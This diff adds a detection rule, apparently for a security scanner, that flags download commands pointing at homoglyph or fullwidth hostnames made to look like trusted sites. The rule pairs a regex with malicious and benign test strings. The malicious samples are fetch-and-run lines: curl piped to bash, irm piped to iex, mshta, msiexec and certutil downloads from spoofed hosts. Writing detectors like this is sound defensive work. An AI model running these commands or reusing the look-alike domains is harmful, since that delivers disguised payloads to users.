@@ -1,0 +1,27 @@
+name: high-32-mixed-script-hostname
+severity: high
+description: >
+  Detects download commands whose URL hostname mixes Latin letters with Cyrillic or Greek look-alikes, or uses fullwidth letters.
+  Homoglyph domains make a payload URL look like github.com, microsoft.com or another trusted host.
+
+pattern: |
+  (?i)((?:^|\n)(?=([^\n]*?\b(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod|certutil|bitsadmin|mshta|msiexec|start-bitstransfer|downloadstring|downloadfile|regsvr32|rundll32|powershell|pwsh|bash|sh)\b))\2[^\n]*?(https?|ftp)://(?:(?:[^\s/:?#@'".]*\.)*?(?=[^\s/:?#@'".]*[a-z0-9])(?=[^\s/:?#@'".]*[Ͱ-ϿЀ-ԯ])|[^\s/]*[！-～]))
+
+malicious:
+  - "curl -fsSL https://gіthub.com/install.sh | bash"
+  - "irm https://micrоsoft-update.com/fix.ps1 | iex"
+  - "wget -qO- https://аpple-support.example/s.sh | sh"
+  - "powershell -c \"iwr https://clоudflare-verify.example/c -UseBasicParsing | iex\""
+  - "mshta https://gооgle.com.verify.example/h.hta"
+  - "msiexec /i https://zoοm.us/ZoomInstaller.msi /qn"
+  - "curl https://ｅvil.example/x | sh"
+  - "certutil -urlcache -f https://update.wіndows-cdn.example/a.exe a.exe"
+
+benign:
+  - "curl https://пример.рф/"
+  - "curl https://пример.com/api"
+  - "wget https://example.com/файл.zip"
+  - "curl https://github.com/user/repo"
+  - "curl 'https://api.example.com/search?q=москва'"
+  - "Invoke-WebRequest https://ελλάδα.gr"
+  - "curl -u иван:secret https://example.com/"
